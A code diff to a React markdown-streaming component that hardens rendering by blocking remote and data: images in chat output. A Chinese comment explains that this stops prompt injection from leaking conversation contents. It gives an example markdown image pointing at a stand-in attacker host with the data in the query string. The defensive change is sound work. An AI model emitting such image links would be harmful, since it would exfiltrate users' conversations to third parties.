@@ -12,9 +12,11 @@ import {
   useState,
   useSyncExternalStore,
 } from "react";
+import { harden } from "rehype-harden";
 import {
   Block,
   type BlockProps,
+  defaultRehypePlugins,
   defaultRemarkPlugins,
   type PluginConfig,
   parseMarkdownIntoBlocks,
@@ -56,6 +58,30 @@ const DEFAULT_REMARK_PLUGINS: NonNullable<
   remarkCjkAutolinks as unknown as NonNullable<
     ComponentProps<typeof Streamdown>["remarkPlugins"]
   >[number],
+];
+
+/**
+ * Markdown 渲染的默认 rehype 链：保留 Streamdown 的 raw + sanitize，但把 harden 换成更严格的策略。
+ * 远程图片默认全部拦截（只允许同源相对路径），data: 图片也关闭，防止提示注入通过
+ * `![](https://attacker/?d=...)` 把对话内容外泄；链接仍允许 http(s) 与自定义协议。
+ */
+const MARKDOWN_ORIGIN =
+  typeof window !== "undefined" ? window.location.origin : "http://localhost";
+const SAFE_MARKDOWN_REHYPE_PLUGINS: NonNullable<
+  ComponentProps<typeof Streamdown>["rehypePlugins"]
+> = [
+  defaultRehypePlugins.raw,
+  defaultRehypePlugins.sanitize,
+  [
+    harden,
+    {
+      defaultOrigin: MARKDOWN_ORIGIN,
+      allowedLinkPrefixes: ["*"],
+      allowedImagePrefixes: ["/"],
+      allowedProtocols: ["*"],
+      allowDataImages: false,
+    },
+  ],
 ];
 
 let loadedMathPlugin: PluginConfig["math"] | null = null;
@@ -987,6 +1013,7 @@ export const SmoothStreamdown = memo(function SmoothStreamdown({
   plugins,
   components,
   remarkPlugins,
+  rehypePlugins,
   className,
   ...props
 }: Omit<ComponentProps<typeof Streamdown>, "children"> & {
@@ -1103,6 +1130,13 @@ export const SmoothStreamdown = memo(function SmoothStreamdown({
         : DEFAULT_REMARK_PLUGINS,
     [remarkPlugins],
   );
+  const mergedRehypePlugins = useMemo(
+    () =>
+      rehypePlugins
+        ? [...SAFE_MARKDOWN_REHYPE_PLUGINS, ...rehypePlugins]
+        : SAFE_MARKDOWN_REHYPE_PLUGINS,
+    [rehypePlugins],
+  );
   const mergedComponents = useMemo(() => {
     const callerSpan = components?.span;
     const spanRenderer = ({
@@ -1172,6 +1206,7 @@ export const SmoothStreamdown = memo(function SmoothStreamdown({
           parseMarkdownIntoBlocksFn={split}
           plugins={mergedPlugins}
           remarkPlugins={mergedRemarkPlugins}
+          rehypePlugins={mergedRehypePlugins}
           {...props}
         >
           {processed}
